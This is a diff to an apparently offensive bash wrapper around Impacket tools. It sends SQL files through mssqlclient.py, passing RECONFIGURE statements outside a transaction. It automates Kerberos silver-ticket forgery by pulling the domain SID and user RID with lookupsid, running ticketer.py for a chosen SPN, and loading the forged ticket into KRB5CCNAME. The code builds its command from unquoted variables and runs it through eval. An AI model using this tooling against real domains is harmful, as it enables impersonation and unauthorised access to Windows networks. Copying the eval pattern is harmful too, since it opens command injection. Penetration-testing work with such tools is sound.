@@ -241,9 +241,14 @@ run_impacket_mssqlclient() {
     fi
     if [[ ! -z $sql_cmd ]];then    
         local escaped_cmd=$(echo "$sql_cmd" | sed -E "s/\"/'/g")
-        escaped_cmd="BEGIN TRANSACTION; $escaped_cmd; COMMIT;"
-        echo "$escaped_cmd" > query.sql
-        impacket_additional_options+=" -file query.sql"
+        if [[ $sql_cmd == *"RECONFIGURE"* ]]; then
+            echo "$escaped_cmd" > query.sql
+            impacket_additional_options+=" -file query.sql"
+        else
+            escaped_cmd="BEGIN TRANSACTION; $escaped_cmd; COMMIT;"
+            echo "$escaped_cmd" > query.sql
+            impacket_additional_options+=" -file query.sql"    
+        fi
     elif pgrep -f "mssqlclient.py .*$target_ip"; then
         echo "Impacket MSSQLClient is already running, please stop it first."
         return 0   
@@ -290,11 +295,16 @@ run_impacket_lookupsid() {
 
 run_impacket_silverticket() {
     echo "Running Impacket SilverTicket..."
-    if [[ -z $spn ]]; then
-        spn="host/$domain"
-        echo "SPN not set, using default: $spn"
+    if [[ ! -z $spn ]]; then
+        # Support the old method of setting spn
+        echo "Using spn variable, please change to target_spn instead."
+        target_spn="$spn"
     fi
-    ticket_additional_option="-spn $spn"
+    if [[ -z $target_spn ]]; then
+        target_spn="host/$domain"
+        echo "SPN not set, using default: $target_spn"
+    fi
+    local ticket_additional_option="-spn $target_spn"
     run_impacket_ticketer
 }
 
@@ -304,14 +314,14 @@ run_impacket_ticketer() {
         echo "Ticket target_username must be set before running ticketer."
         return 1
     fi
-    domain_information=$(run_impacket_lookupsid)
-    domain_sid=$(echo "$domain_information" | grep "Domain SID" | awk -F': ' '{print $2}' )
+    local domain_information=$(run_impacket_lookupsid)
+    local domain_sid=$(echo "$domain_information" | grep "Domain SID" | awk -F': ' '{print $2}' )
     if [[ -z $domain_sid ]]; then
         echo "Failed to extract Domain SID from LookUpSID output."
         return 1
     fi
     echo "Domain SID: $domain_sid"
-    target_user_sid=$(echo "$domain_information" | grep "$target_username" | awk -F ':' '{print $1}')   
+    local target_user_sid=$(echo "$domain_information" | grep "$target_username" | awk -F ':' '{print $1}')   
     if [[ -z $target_user_sid ]]; then
         echo "Failed to extract User SID for $target_username from LookUpSID output."
         return 1
@@ -333,9 +343,16 @@ run_impacket_ticketer() {
     #if [[ ! -z $username ]] && [[ ! -z $password ]]; then
     #    ticket_authentication_option+="-request -user $username -password '$password' "
     #fi
+    if [[ -f "$target_username.ccache" ]]; then
+        rm "$target_username.ccache"
+    fi
     local ticketer_command="ticketer.py -domain-sid $domain_sid -user-id $target_user_sid -domain $domain $ticket_hash_option $ticket_authentication_option $ticket_additional_option \"$target_username\""
     echo $ticketer_command
     eval $ticketer_command
+    if [[ -f "$target_username.ccache" ]]; then
+        echo "Ticket successfully created: $target_username.ccache"
+        KRB5CCNAME="$target_username.ccache"
+    fi
 
 }
 
